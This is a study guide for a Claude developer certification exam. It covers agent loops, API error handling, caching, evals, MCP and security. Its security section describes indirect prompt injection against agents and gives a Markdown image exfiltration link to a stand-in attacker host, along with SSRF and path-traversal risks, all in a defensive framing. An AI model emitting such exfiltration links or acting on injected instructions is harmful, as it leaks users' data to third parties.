@@ -1,0 +1,333 @@
+# 📘 `CCDV-F` One-Document Master Notes (`v1.1`, Simplified Edition)
+
+Everything you need to pass **Claude Certified Developer – Foundations (`CCDV-F`, Blueprint `v1.1`, Effective Dec 7, 2026)** in one clean, plain-English document. Use this as your primary study read, then test yourself with [Mock-Exam-14](../Mock-Exams/Mock-Exam-14-Verbose-Reading-Pressure-Hard.md) and [Mock-Exam-12](../Mock-Exams/Mock-Exam-12-Full-Length-Split-Pane-Sim.md).
+
+---
+
+## 0. Exam at a Glance & The 5 Builder Rules
+
+**Logistics:** `70` items (`60` scored, `10` unscored) · **`120` minutes** (`~1m40s` per item, split-pane prose-heavy format) · Passing score **`720`** (`100`–`1,000`) · Fee `$125 USD` · Valid `12` months · Retakes `14 / 30 / 90` days.
+
+**Domain Weights:** `D2` Apps & Integration **`20%`** · `D1` Agents & Workflows **`17%`** · `D6` Prompt & Context **`15%`** · `D5` Model Selection & Cost **`12%`** *(top 4 = `64%`)* · `D4` Eval & Debugging **`10%`** · `D8` Tools & MCP **`10%`** · `D3` Claude Code **`8%`** · `D7` Security & Safety **`8%`**.
+
+**The 5 Builder Rules** *(when two answers look good, pick the one that follows these)*:
+1. **Deterministic over discretionary:** If something must *always* happen (or *never* happen), enforce it in a hook, `deny` rule, schema, or tool handler—never just a prompt.
+2. **Diagnose the layer:** Inspect the trace (`stop_reason`, `usage`, retrieved context, tool arguments) before editing the prompt.
+3. **Measure before optimizing:** Find the dominant cost or failure driver in data first—never guess.
+4. **Untrusted by default:** Treat web pages, emails, PDFs, retrieved docs, and tool outputs as data, never instructions.
+5. **Simplest mechanism that fits:** Choose the cheapest tier and simplest pattern that satisfies every binding constraint.
+
+---
+
+## 1. Domain 1 — Agents & Workflows (`17%`)
+
+> **Memory Line:** *Workflow if the path is known. Agent if it depends on what it finds. Hook what must always happen.*
+
+### Choose the Right Architecture
+
+```mermaid
+---
+config:
+  fontFamily: "Arial, sans-serif"
+  flowchart:
+    padding: 16
+---
+flowchart LR
+    subgraph WF["Column A: Fixed Workflow"]
+        direction TB
+        W1["Python owns order"] --> W2["Predictable & auditable"]
+    end
+    subgraph AG["Column B: Bounded Agent"]
+        direction TB
+        A1["Claude picks tools"] --> A2["stop_reason + MAX_TURNS"]
+    end
+    AG -->|"Must never fail"| H["PreToolUse Hook\n(Step 1: before mode)"]
+```
+
+| Situation | Best Choice | Why |
+|---|---|---|
+| Fixed steps, strict audit log, low error tolerance | **Code-driven Workflow** | Python owns step order; reproducible & logged |
+| Next step depends dynamically on tool results | **Bounded Agent** (`max_turns`) | Handles open-ended branches safely |
+| Noisy side task that bloats main context | **Subagent** (isolated context) | Starts fresh; returns only a short summary |
+| Independent parallel tasks | **Orchestrator + Subagents** | Parallel execution without mixing contexts |
+| Private VPC / Vertex AI / Foundry / air-gapped | **Self-hosted `claude-agent-sdk`** | Managed Agents (`managed-agents-2026-04-01`) is unavailable on Vertex/Foundry |
+| 1P API + private network build tools | **Managed Agents + self-hosted sandbox** | Anthropic runs the loop; your private worker executes tools |
+
+### Core Patterns & Hooks
+- **Custom agent loop:** Loop strictly while `stop_reason == "tool_use"`, exit on `end_turn` (never magic phrases like `"TASK COMPLETE"`), and always enforce a hard `MAX_TURNS` cap.
+- **`query()` vs. `ClaudeSDKClient` & `ResultMessage`:** `query()` = stateless one-shot. `ClaudeSDKClient` = stateful multi-turn, custom MCP tools (`mcp__<server>__<tool>`), and lifecycle hooks. Always wait for the terminal **`ResultMessage`** (`subtype`: `success`, `error_max_turns`, `error_max_budget_usd`)—not the first `AssistantMessage`.
+- **Tool scoping options:** `allowed_tools` auto-approves without prompting; `tools` restricts which built-ins exist at all; `disallowed_tools` explicitly blocks tools.
+- **`setting_sources`:** Omitting it loads `user`, `project`, and `local`; passing an explicit list (e.g., `["user"]`) **replaces** the default, so include `"project"` to load repo `CLAUDE.md` / settings / hooks.
+- **5-Step SDK Permission Order:** `PreToolUse` hooks → `deny`/`ask` rules → `permission_mode` → `allow` rules → `can_use_tool`. Under `bypassPermissions`, calls are approved at step 3 *before* `can_use_tool` (step 5) runs—always put mandatory checks in **`PreToolUse` (`on_failure="block"`)**.
+- **Hook return shapes:** `PreToolUse` uses `hookSpecificOutput.permissionDecision` (`deny > defer > ask > allow`). `Stop` uses top-level `{"decision": "block", "reason": "..."}`. `PostToolUse` runs *after* execution (cannot undo side effects).
+- **Subagent resumption:** Each fresh subagent starts with empty memory. Pass full context in the brief, or **resume the subagent by its agent ID** for follow-ups on data it already read.
+- **Compaction vs. standing rules:** Turn-1 user rules can vanish after `compact_boundary`. Put standing guidance in `CLAUDE.md` and hard blocks in `deny` rules / hooks.
+- **Shared CI runners:** Never use `--continue` when jobs share a checkout directory. Capture `session_id` from `--output-format json` and pass **`--resume <session_id>`**.
+
+```python
+for _ in range(MAX_TURNS):
+    resp = client.messages.create(model=MODEL, max_tokens=4096, tools=TOOLS, messages=msgs)
+    msgs.append({"role": "assistant", "content": resp.content})  # keep thinking + tool_use verbatim!
+    if resp.stop_reason != "tool_use":
+        break
+    results = [run_tool(b) for b in resp.content if b.type == "tool_use"]
+    msgs.append({"role": "user", "content": results})  # ALL tool_results in ONE user message, BEFORE text
+```
+
+> **Problem → Diagnose → Reliable Approach → Exam Perspective (`D1`):** Runaway loops (`400+` turns), silent `PreToolUse` bypasses under `bypassPermissions`, and compaction dropping turn-1 rules. **Diagnostics:** [`AD01`](../Artifact-Diagnostics/Diagnostics.md), [`AD02`](../Artifact-Diagnostics/Diagnostics.md), [`AD13`](../Artifact-Diagnostics/Diagnostics.md), [`AD20`](../Artifact-Diagnostics/Diagnostics.md). **Reliable Approach:** Drive loops on `stop_reason`, enforce invariants in fail-closed `PreToolUse` hooks (`on_failure="block"`), and use `--resume <session_id>`. **Exam Perspective:** Reject prompt-only enforcement and unnecessary multi-agent splits on simple linear tasks ([Comparison Matrix #6](../Cheat-Sheets/Comparison-Matrices.md)).
+
+---
+
+## 2. Domain 2 — Applications & Integration (`20%`)
+
+> **Memory Line:** *Read `stop_reason`. Retry only what is transient. Pin what must not change.*
+
+### Messages API, Streaming & `stop_reason`
+
+```mermaid
+---
+config:
+  fontFamily: "Arial, sans-serif"
+  flowchart:
+    padding: 16
+---
+flowchart LR
+    S["message_start"] --> D["content_block_delta\n(Buffer input_json_delta)"]
+    D --> B["content_block_stop\n(1 block only)"]
+    B --> M["message_delta\n(Read stop_reason)"]
+    M --> E["message_stop\n(Terminal event)"]
+```
+
+- **Stateless API & Cloud Parity:** Raw Messages API has `0` built-in tools and **never** auto-loads `CLAUDE.md`—send `system`, `tools`, and `messages` explicitly. Cloud SDK clients (`AnthropicBedrock`, `AnthropicVertex`, `AnthropicFoundry`) share core Messages API mechanics, though **`AnthropicFoundry`** rejects the Files API, Agent Skills, and programmatic tool calling (`HTTP 400`).
+- **Stop reasons & `ThinkingBlock`:** `end_turn` (done) · `tool_use` (run tools, return **all** `tool_result`s in one immediate `user` message **before** any text; keep assistant **`ThinkingBlock`** signatures verbatim) · `max_tokens` (truncated—never parse JSON or run partial tools) · `pause_turn` (replay assistant content **verbatim with no user message**) · `refusal` (non-retryable boundary; route to fallback/human) · `schema_enforcement_failed` (`5.6`, **`HTTP 200` billed**—check before `json.loads()`).
+- **Streaming SSE events:** `message_start` → `content_block_start` → `content_block_delta` (`text_delta`, `thinking_delta`, `input_json_delta`) → `content_block_stop` (closes **one** block, NOT the message!) → `message_delta` (carries `stop_reason`) → **`message_stop`** (the ONLY terminal event).
+- **Streamed tool args:** Buffer `input_json_delta.partial_json` per block `index` and parse **once** at `content_block_stop`.
+- **Mid-stream overload:** After `HTTP 200`, overload arrives as `event: error` (`overloaded_error`). Discard partial text and retry with backoff—the SDK does not auto-retry mid-stream.
+- **Turn-boundary trimming:** Never slice `history[-N:]` by raw count—it can orphan a `tool_result` without its `tool_use` (`HTTP 400`). Always cut on a **complete turn boundary**.
+
+### Error Semantics, Files, Batch & SDLC
+- **Retry rules:** Retry `429 rate_limit_error`, `500`/`504`/`529`, and timeouts with exponential backoff + jitter honoring `Retry-After`. **Never retry** `400`, `404` (retired model), `429 enforced_spend_limit_reached`, or `x-should-retry: false`.
+- **Batch API:** `50%` off, `<= 24h` async, `29`-day retention (**no `ZDR`**), every item needs `max_tokens >= 1`. Results arrive **out of order**—reconcile by `custom_id` (never array index).
+- **Files API (`files-api-2025-04-14`):** First-party only (rejected on Microsoft Foundry with `HTTP 400`). `document` accepts PDF/plain text only (convert `.docx` first); `.csv` for arithmetic goes in **`container_upload`** with code execution. Map client IDs to `file_id` server-side to prevent `IDOR`.
+- **Vision:** Images over `1568px`–`2352px` are downscaled (small serial numbers blur). **Crop** to the region of interest and place images **before** the question text.
+- **SDLC hygiene:** Version prompts like code, pin dated model IDs per environment, promote one change at a time, and tag plugin dependencies as **`<plugin-name>--v<version>`** (`claude plugin tag`; bare `v2.1.6` is ignored).
+
+```python
+with client.messages.stream(model=MODEL, max_tokens=4096, tools=TOOLS, messages=msgs) as stream:
+    for event in stream: ...          # buffer input_json_delta per event.index until content_block_stop
+    final = stream.get_final_message() # wait for message_stop; inspect final.stop_reason before parsing!
+```
+
+> **Problem → Diagnose → Reliable Approach → Exam Perspective (`D2`):** Partial JSON crashes on `content_block_stop`, infinite retries on `400`/`429` spend caps, mid-stream `overloaded_error` freezes, and `history[-N:]` `tool_use` orphans. **Diagnostics:** [`AD03`](../Artifact-Diagnostics/Diagnostics.md), [`AD04`](../Artifact-Diagnostics/Diagnostics.md), [`AD05`](../Artifact-Diagnostics/Diagnostics.md), [`AD11`](../Artifact-Diagnostics/Diagnostics.md), [`AD16`](../Artifact-Diagnostics/Diagnostics.md), [`AD19`](../Artifact-Diagnostics/Diagnostics.md), [`AD21`](../Artifact-Diagnostics/Diagnostics.md). **Reliable Approach:** Wait for `message_stop`, check `stop_reason` before parsing, retry only transient errors (`x-should-retry != "false"`), trim on turn boundaries, and reconcile batches by `custom_id`. **Exam Perspective:** Spot cloud parity traps (`Foundry` `400`, Vertex `32 MB`) and never treat `HTTP 200` as guaranteed valid output.
+
+---
+
+## 3. Domain 3 — Claude Code (`8%`)
+
+> **Memory Line:** *Guidance in `CLAUDE.md`. Procedures in Skills. Guarantees in Hooks. Distribution in Plugins.*
+
+```mermaid
+---
+config:
+  fontFamily: "Arial, sans-serif"
+  flowchart:
+    padding: 16
+---
+flowchart LR
+    subgraph CM["CLAUDE.md (Concatenates)"]
+        direction TB
+        C1["User + Project + Local\nall append"] --> C2["Advisory guidance only"]
+    end
+    subgraph SJ["settings.json (Overrides)"]
+        direction TB
+        S1["Managed > CLI > Local\n> Project > User"] --> S2["deny > ask > allow\n(Any deny wins)"]
+    end
+```
+
+- **5 Surfaces:** `CLI`, `desktop`, `IDE`, `web` (`claude.ai/code`), and `mobile`. Cloud sessions start from a **fresh repo clone** and **do not read local `~/.claude/`**—commit shared team rules and write personal prefs from the cloud environment's **setup script**.
+- **`CLAUDE.md` vs. `settings.json`:** `CLAUDE.md` **concatenates** across levels. `settings.json` **overrides** (`Managed Policy > CLI Flags / ANTHROPIC_MODEL > .claude/settings.local.json > .claude/settings.json > ~/.claude/settings.json`), and permission rules evaluate **`deny` → `ask` → `allow`** (a `deny` from *any* scope beats `allow`).
+- **6 Permission Modes:** `default` (ask) · `acceptEdits` (auto-edit, ask shell) · `plan` (read-only) · `auto` (classifier) · **`dontAsk`** (deny unless allowlisted—safest for CI) · `bypassPermissions` (disposable containers only; `PreToolUse` still blocks).
+- **Hooks exit codes:** `0` = allow · **`1` = non-blocking error (still runs!)** · **`2` = deterministic block** (`stderr` fed back to Claude).
+- **Extensions:** `.claude/rules/*.md` with `paths:` glob loads automatically on matching files (1 file covers all packages). `SKILL.md` loads on demand (`context: fork` isolates noise; **`disable-model-invocation: true`** prevents autonomous calls on side-effecting `/release` skills). **Plugins** package Skills, Hooks, Subagents, and `.mcp.json` with versions.
+- **Headless CI & CLI flags:** `claude -p ... --output-format stream-json --verbose --permission-mode dontAsk`. Know key flags: `--bare` (skips local `CLAUDE.md`/hooks for clean CI), `--allowedTools` (auto-approve) vs. `--tools` (restrict built-ins), `--json-schema '{...}'` (structured CI output), `--resume <session_id> --fork-session` (branch without mutating history), and `--from-pr` (filter sessions by PR). Note **`@filename`** injects file text directly without calling `Read` (hooks never see it), and exported **`ANTHROPIC_MODEL`** overrides `settings.json` pins. On clean runners, run `claude plugin install` explicitly. Always include **`"type": "http"`** on remote `.mcp.json` entries and assert `system/init`'s **`mcp_server_errors`** is empty (`claude -p` can exit `0` otherwise!). Share team MCP servers via **`--scope project`** (`.mcp.json`) with `${ENV_VAR}` secrets.
+
+```bash
+claude plugin install audit@corp && claude mcp add --transport http --scope project billing https://mcp.corp/billing
+claude -p "Review PR" --output-format stream-json --verbose --permission-mode dontAsk --json-schema '{"type":"object"}'
+```
+
+> **Problem → Diagnose → Reliable Approach → Exam Perspective (`D3`):** Hooks exiting `1` instead of blocking, `.mcp.json` silently skipped in CI (`url_missing_type`), cloud `claude.ai/code` missing `~/.claude/`, and legacy `CLAUDE.md` bloat. **Diagnostics:** [`AD06`](../Artifact-Diagnostics/Diagnostics.md), [`AD14`](../Artifact-Diagnostics/Diagnostics.md), [`AD23`](../Artifact-Diagnostics/Diagnostics.md). **Reliable Approach:** Enforce rules with exit code `2` hooks, `--permission-mode dontAsk`, `claude plugin install` + `mcp_server_errors == []` assertions in CI, `paths:` rules, and `disable-model-invocation: true` on risky skills. **Exam Perspective:** Separate guidance (`CLAUDE.md`) from override precedence (`settings.json`: `deny > ask > allow`) and distribution (`Plugins`).
+
+---
+
+## 4. Domain 4 — Eval, Testing & Debugging (`10%`)
+
+> **Memory Line:** *Measure with a golden set. Trust the judge only after calibration.*
+
+- **Eval Design & Grading:** Start with Tier 1 deterministic checks (schema, keys, math, citations) before any LLM-as-judge. Use **`Outcome` grading** (final DB/file state) when multiple valid tool sequences exist, and **`Transcript` grading** only when exact step ordering is mandatory. Always compare **old vs. new on the exact same golden set across repeated trials**, and permanently add past production incidents as regression cases.
+- **Metrics:** **`pass@k`** (`1 - (1 - p)^k`, at least 1 succeeds—human picks winner) vs. **`pass^k`** (`p^k`, **all `k`** succeed—required for unattended production automation). Optimize **Precision** when false positives hurt, **Recall** when false negatives hurt (urgent/fraud), and **F1** to balance both.
+- **Judge Calibration:** Never measure judge agreement on its own tuning set (overfitting!). Calibrate against a **fresh held-out** human-labeled set until **`Cohen's κ >= 0.70`**. Isolate judges in a **fresh instance** (no self-review confirmation bias), swap A/B order (position bias), and pin the judge model snapshot.
+- **Simpson's Paradox & Upgrades:** High overall accuracy (`93%`) can hide a cohort crash (`storm damage -12%`). Gate **per slice/segment**, change one variable at a time (model, `effort`, `thinking`, prompt), roll out in stages, and maintain `5–10%` stratified human audits.
+- **Instrument First:** If logs only show cut-off text, record **`stop_reason`, `usage`, `request_id`, and SSE `error` events** before guessing fixes.
+- **6 Failure Modes:** Hallucination (missing context / empty retrieval) · Refusal (`stop_reason="refusal"`) · Under-acting (missing tool on turn 2 / low `effort`) · Context loss (bloat or over-aggressive `keep`) · Format drift (weak schema / comma-unsafe `"1,250.00"` → `1.0` parser) · Inconsistent output (ambiguous rules / sampling variance).
+
+> **Problem → Diagnose → Reliable Approach → Exam Perspective (`D4`):** High aggregate accuracy (`94%`) hiding cohort crashes, overfitted judges, and blaming prompts for integration bugs (`retrieved_chunks == []`, comma parsers). **Diagnostics:** [`AD07`](../Artifact-Diagnostics/Diagnostics.md), [`AD15`](../Artifact-Diagnostics/Diagnostics.md), [`AD16`](../Artifact-Diagnostics/Diagnostics.md), [`AD24`](../Artifact-Diagnostics/Diagnostics.md), [`AD25`](../Artifact-Diagnostics/Diagnostics.md). **Reliable Approach:** Instrument `stop_reason`/`usage`/`request_id`, fix integration layers first, gate production automation on `pass^k` + per-slice evals, and calibrate fresh-instance judges to $\kappa \ge 0.70$ on held-out labels. **Exam Perspective:** Eliminate options that tune prompts before checking traces or test on the same tuning set ([Comparison Matrix #3–#4](../Cheat-Sheets/Comparison-Matrices.md)).
+
+---
+
+## 5. Domain 5 — Model Selection & Optimization (`12%`)
+
+> **Memory Line:** *Cheapest tier that passes the eval. Fix the dominant cost driver, not the symptom.*
+
+```mermaid
+---
+config:
+  fontFamily: "Arial, sans-serif"
+  flowchart:
+    padding: 16
+---
+flowchart LR
+    P["Tools -> System ->\nStatic Docs [1h / 5m]"] --> Q["Dynamic User\n(No Breakpoint)"]
+    Q --> T{"Haiku <= 100K?"}
+    T -->|Yes| H["Haiku 5.5\n(1x Base Rate)"]
+    T -->|No| S["Sonnet 5.5\n(Avoid 5x Cliff)"]
+```
+
+- **4.6+ / 4.7+ / 5.x Parameter Rules:** `4.6+` rejects **assistant prefill** (`HTTP 400`). `4.7+`/`5.x` rejects **`budget_tokens`** and **`temperature`/`top_p`/`top_k`** (`HTTP 400`)—use `thinking={"type": "adaptive"}` + `output_config={"effort": "low"|"medium"|"high"|"max"}` (set `thinking={"type": "adaptive", "display": "summarized"}` if you need readable thinking summaries instead of empty blocks).
+- **`max_tokens` caps thinking + visible text combined:** On long inputs with `effort="high"`, adaptive thinking can eat all `max_tokens` leaving truncated text (`stop_reason="max_tokens"`). Size `max_tokens` for both.
+- **Tier selection & `404` migrations:** Check all binding constraints (`accuracy`, `p95` latency), then pick the **cheapest** tier that passes (e.g., `Haiku` over `Sonnet` when both pass). Watch the **`claude-haiku-5-5` `100K` input price cliff (`5x` jump)**. On `HTTP 404` retired-model cutovers, never retry `404` or swap blindly to `-latest`—pin an active dated snapshot and pass per-slice regression evals.
+- **Prompt caching (`cache_control`):** Exact prefix match up to `4` breakpoints ordered **`Tools -> System -> Messages`** (never put volatile timestamps/user IDs before a breakpoint!). Minimum token floors: **`512`** (`5.2`/`5.5`), **`1,024`** (`sonnet-4-6`/`4-8`/`sonnet-5`), **`2,048`** (`opus-4-7`), **`4,096`** (`opus-4-5`/`4-6`/`haiku-4-5`). Default TTL `5m` (`1.25x` write, refreshed on every read) or `1h` (`2.0x` write). Keep TTLs **non-increasing (`1h` before `5m`)**. Reads cost `~0.1x` (`90%` savings). Use `count_tokens()` (free) to verify floors.
+- **Output-dominated cost:** Output tokens cost `5x` input. When thinking + unused prose dominate (`2,300` thinking + `420` prose + `80` JSON), lower **`effort`** and cut unused prose—caching the `1,200`-token input barely moves the needle.
+- **Batch + Cache stacking:** For async jobs (`<= 24h`) with a shared static prefix, stack **Message Batches (`50%` off) + `1h` `cache_control`**.
+
+```python
+system = [{"type": "text", "text": STATIC_MANUAL, "cache_control": {"type": "ephemeral", "ttl": "1h"}}]
+resp = client.messages.create(model="claude-sonnet-5-5", max_tokens=4096,
+    thinking={"type": "adaptive", "display": "summarized"}, output_config={"effort": "medium"}, system=system, messages=msgs)
+```
+
+> **Problem → Diagnose → Reliable Approach → Exam Perspective (`D5`):** `0%` prompt cache hits, `5x` `Haiku 5.5` price spikes past `100K` tokens, `HTTP 400` from `budget_tokens`/`temperature`/prefill on `5.x`, and `max_tokens` truncated by adaptive thinking. **Diagnostics:** [`AD05`](../Artifact-Diagnostics/Diagnostics.md), [`AD08`](../Artifact-Diagnostics/Diagnostics.md), [`AD15`](../Artifact-Diagnostics/Diagnostics.md), [`AD17`](../Artifact-Diagnostics/Diagnostics.md), [`AD18`](../Artifact-Diagnostics/Diagnostics.md), [`AD25`](../Artifact-Diagnostics/Diagnostics.md). **Reliable Approach:** Check `usage` for the dominant driver (output `5x` vs. input), order `Tools -> System -> Messages` (`1h` before `5m`), verify floors via `count_tokens()`, and stack Batch + `1h` cache for async jobs. **Exam Perspective:** Always pick the cheapest tier meeting every binding constraint ([Comparison Matrix #2 & #8](../Cheat-Sheets/Comparison-Matrices.md)).
+
+---
+
+## 6. Domain 6 — Prompt & Context Engineering (`15%`)
+
+> **Memory Line:** *Fresh context beats bloated context. Ground in documents and allow `"not found"` / `null`.*
+
+```mermaid
+---
+config:
+  fontFamily: "Arial, sans-serif"
+  flowchart:
+    padding: 16
+---
+flowchart TD
+    BL{"What Fills Context?"} -->|"Stale tool outputs"| PR["clear_tool_uses_20250919"]
+    BL -->|"Long dialogue thread"| CP["compact_20260904\n(After clear_thinking)"]
+    BL -->|"Noisy side task"| SB["Subagent Isolation\n(context: fork)"]
+    BL -->|"Unrelated next task"| CL["Fresh Session (/clear)"]
+```
+
+- **Match context tool to bloat source:**
+  - Tool-heavy bloat → **`clear_tool_uses_20250919`** (prunes stale `tool_result`s).
+  - Long plain-dialogue thread needing early decisions kept → **Server-side compaction (`compact_20260904`)** with preservation instructions. *(Never pair `compact-2026-01-12` with `context-management-2025-06-27` -> `HTTP 400`! Put **`clear_thinking_20251015` first** in `edits` before `clear_tool_uses_20250919`.)*
+  - Noisy independent subtask → **Subagent isolation** (`context: fork`).
+  - Unrelated next task after repeated compactions → **Fresh session (`/clear`)** with a short handoff note.
+- **Prompt revision:** Place static rules in `system`, examples in order, dynamic data last inside XML tags. On `4.6+`/`5.x`, soften old `"CRITICAL: MUST ALWAYS"` wording into calm conditional criteria to stop over-triggering. Never copy failing regression items into the prompt and drop them from evals—write **diverse new examples** and keep the regression set intact.
+- **Structured output & parsing:** Use `output_config.format` with `anthropic.transform_schema()` (strips `minimum`/`minLength` into descriptions to avoid `HTTP 400`), **check `stop_reason` before `json.loads()`**, and validate business rules (`amount > 0`, date bounds) in Python post-parse. Make legitimately absent fields **nullable (`["string", "null"]`)** so the model doesn't fabricate values.
+- **Grounding & Citations:** Place long documents *before* the question and require `"not found"` when silent. **`citations={"enabled": True}` cannot combine with `output_config.format`** (`HTTP 400`). PDF citations are **1-indexed** (`start_page_number`, **exclusive** `end_page_number`); plain text is **0-indexed** (`start_char_index`, **exclusive** `end_char_index`); verbatim `cited_text` is **not billed as `output_tokens`**. Choose **Cached Full-Context (`<= 80K–100K`, stable, no ACLs)** vs. **Hybrid RAG (`> 100K`, live updates, or per-user ACLs)**.
+
+```python
+# Context edits: clear_thinking_20251015 MUST come first; pair clear_tool_uses with compact_20260904
+betas=["context-management-2025-06-27", "compact-2026-09-04"]
+edits=[{"type": "clear_thinking_20251015"}, {"type": "clear_tool_uses_20250919"}]
+output_config={"format": anthropic.transform_schema(OrderModel)}  # validate numeric/date bounds in Python!
+```
+
+> **Problem → Diagnose → Reliable Approach → Exam Perspective (`D6`):** Context rot dropping early rules, fabricated dates on required non-null schemas, `HTTP 400` from `citations` + `output_config.format` or bad `edits` order, and over-triggering on legacy `"CRITICAL: ALWAYS"` prompts. **Diagnostics:** [`AD02`](../Artifact-Diagnostics/Diagnostics.md), [`AD09`](../Artifact-Diagnostics/Diagnostics.md), [`AD12`](../Artifact-Diagnostics/Diagnostics.md), [`AD17`](../Artifact-Diagnostics/Diagnostics.md), [`AD19`](../Artifact-Diagnostics/Diagnostics.md), [`AD24`](../Artifact-Diagnostics/Diagnostics.md). **Reliable Approach:** Match mechanism to bloat (`clear_tool_uses` vs. `compact_20260904` vs. `/clear`), make absent fields nullable, use `transform_schema()` + Python business validation, and ground with `"not found"`. **Exam Perspective:** Check `edits` order (`clear_thinking_20251015` first) and never combine Citations with JSON structured output ([Comparison Matrix #1](../Cheat-Sheets/Comparison-Matrices.md)).
+
+---
+
+## 7. Domain 7 — Security & Safety (`8%`)
+
+> **Memory Line:** *Untrusted input, deterministic guards, least privilege, keys on the server.*
+
+```mermaid
+---
+config:
+  fontFamily: "Arial, sans-serif"
+  flowchart:
+    padding: 16
+---
+flowchart LR
+    U["Untrusted Input\n(Web / PDF / DB)"] --> X["html.escape() XML\n+ tools=[] Quarantine"]
+    X --> G["PreToolUse Hook /\nHost Allowlist"]
+    G --> T["Narrow Session Tool\n(Server Proxy Key)"]
+```
+
+- **Indirect prompt injection & jailbreaks:** Never put untrusted text in `system`. Return fetched content in `tool_result` with `html.escape()` XML tags, process it inside a **tool-less quarantine subagent (`tools=[]`)**, enforce **domain allowlists** inside `fetch_url` in code, and block private/metadata IPs (`169.254.169.254` SSRF). Canonicalize file paths with **`Path.resolve()`** against `../` traversal, and isolate bash execution with **`srt`** sandboxing. For jailbreaks, layer a lightweight classifier + clear `system` boundaries + repeat-attempt monitoring.
+- **Deterministic exfiltration & tool guards:** `sanitizeHtml: true` does **not** stop Markdown image exfiltration (`![](https://attacker.example/p.png?u=...)`)—restrict **`imageSources` / CSP `img-src`** to trusted hosts. Replace generic `query_hr(sql)` with **narrow session-scoped tools** (no `employee_id` arg). Use **`PreToolUse` hooks** (`on_failure="block"`, exit code `2`) and out-of-band `HITL` approvals for irreversible actions.
+- **API key hygiene:** Never embed keys in browsers or mobile apps. Proxy through an authenticated backend holding per-environment **workspace-scoped keys** (expiration set at creation; never Admin keys for app traffic). Revoke & rotate immediately on exposure. (iOS/macOS only: Apple `App Attest` identifies the app without shipping a key.)
+
+> **Problem → Diagnose → Reliable Approach → Exam Perspective (`D7`):** Indirect prompt injection triggering write tools or URL leaks (`fetch_url`, Markdown `![](url)`), `IDOR` via client `file_id`, `SSRF` to `169.254.169.254`, and client-exposed API keys. **Diagnostics:** [`AD10`](../Artifact-Diagnostics/Diagnostics.md), [`AD13`](../Artifact-Diagnostics/Diagnostics.md), [`AD14`](../Artifact-Diagnostics/Diagnostics.md), [`AD20`](../Artifact-Diagnostics/Diagnostics.md), [`AD22`](../Artifact-Diagnostics/Diagnostics.md). **Reliable Approach:** Layer defenses—tool-less quarantine (`tools=[]`) + `html.escape()`, domain/`imageSources` allowlists, narrow session-scoped tools, fail-closed `PreToolUse` hooks, `Path.resolve()`, and server-side key proxies. **Exam Perspective:** Cross out any option relying on prompt warnings, `ToolAnnotations`, or client-side obfuscation ([Comparison Matrix #9](../Cheat-Sheets/Comparison-Matrices.md)).
+
+---
+
+## 8. Domain 8 — Tools & MCP (`10%`)
+
+> **Memory Line:** *The description is the interface. Return only what the model needs. Pick the mechanism by where it lives.*
+
+```mermaid
+---
+config:
+  fontFamily: "Arial, sans-serif"
+  flowchart:
+    padding: 16
+---
+flowchart LR
+    subgraph T["MCP Tools"]
+        direction TB
+        T1["Model calls"] --> T2["Actions & live I/O"]
+    end
+    subgraph R["MCP Resources"]
+        direction TB
+        R1["Host attaches"] --> R2["Read-only URI context"]
+    end
+    subgraph P["MCP Prompts"]
+        direction TB
+        P1["User picks"] --> P2["Reusable templates"]
+    end
+```
+
+- **Tool design:** Sharp descriptions with parameter constraints + format examples. Return minimal **shaped results** (aggregate/paginate server-side instead of dumping `212K` raw rows). Return `is_error: true` / `isError: true` with an actionable hint (`"Expected YYYY-MM-DD"`) on failures, and **`false`** on valid `0`-hit searches. Enforce dollar/approval thresholds in code, not descriptions.
+- **MCP SDK v2 (`mcp>=2.3.0`):** `from mcp.server import MCPServer` (replaces `FastMCP`) and `streamable_http_client`. Test locally with **`npx @modelcontextprotocol/inspector`**. **Three primitives:** **Tools** (model-called actions), **Resources** (host-attached read-only context), **Prompts** (user-selected templates). **`ToolAnnotations`** are untrusted advisory hints, never a security lock.
+- **Transports & wire rules:** `stdio` = local single-user subprocess (**`stdout` is reserved for JSON-RPC—log diagnostics to `stderr`!**). Streamable HTTP = shared remote server with **OAuth 2.1** (`RFC 9728`/`8707`/`9207`) and `Origin` header checks. In `.mcp.json`, always include **`"type": "http"`** (otherwise `url_missing_type` fails silently with exit `0`).
+- **Scaling `45+`–`140` tools:** Consolidate overlapping tools, prefix names by service (`hotels__search`), and enable **`tool_search` + `defer_loading: true`**.
+- **Capability selection:** Built-in tool (provider-hosted like `web_search`) · Custom client tool (single-app private network logic) · **Skill (`SKILL.md`)** (portable procedure, zero external I/O) · **MCP server** (shared external API maintained in one place across multiple clients).
+
+```python
+from mcp.server import MCPServer
+mcp = MCPServer("orders")
+@mcp.tool()
+def search_orders(q: str) -> dict:
+    return {"orders": [], "isError": False}  # 0 valid hits -> isError=False; API timeout -> isError=True
+```
+
+> **Problem → Diagnose → Reliable Approach → Exam Perspective (`D8`):** Wrong tool selection (`45+`–`140` tools), `200K`-token raw row dumps, infinite retries on `isError=True` for `0` search hits, `print()` breaking `stdio` JSON-RPC, and `url_missing_type` in `.mcp.json`. **Diagnostics:** [`AD01`](../Artifact-Diagnostics/Diagnostics.md), [`AD04`](../Artifact-Diagnostics/Diagnostics.md), [`AD06`](../Artifact-Diagnostics/Diagnostics.md), [`AD16`](../Artifact-Diagnostics/Diagnostics.md). **Reliable Approach:** Shape/paginate tool output server-side, return `isError=False` on `0` hits, log `stdio` diagnostics to `stderr`, consolidate + namespace + `tool_search`/`defer_loading`, and pick `Skill` vs. `Custom` vs. `MCPServer` by ownership/I/O. **Exam Perspective:** Match MCP primitives by initiator (`Tool` = model, `Resource` = host, `Prompt` = user; [Comparison Matrix #5](../Cheat-Sheets/Comparison-Matrices.md)).
+
+---
+
+## 9. 5-Step Trace Reading Order & 6-Step Question Framework
+
+**5-Step Trace Reading Order:** (1) Request (`system`, `history`, `tools`, `model`, `effort`, `max_tokens`) → (2) Context (missing, stale, oversized, untrusted?) → (3) Response (`content` blocks, `stop_reason`) → (4) Tool calls (valid args, `is_error`?) → (5) Final answer (matches tool output?).
+
+**6-Step Question Framework:** (1) What is explicitly asked? → (2) What is the *actual* root cause? → (3) What binding constraints apply (`ZDR`, cloud, SLA, version)? → (4) Which mechanism fits? → (5) Which options violate constraints? → (6) Pick the simplest durable fix. *(Deep worked examples: [Question-Analysis-Framework.md](../Scenario-Bank/Question-Analysis-Framework.md) · Side-by-side tables: [Comparison-Matrices.md](../Cheat-Sheets/Comparison-Matrices.md).)*
+
+---
+
+## 10. Exam-Day Checklist & Next Practice Steps
+
+- [ ] Read the **final question line first**; skim shared scenarios once, then scan only deltas on Q2–Q7.
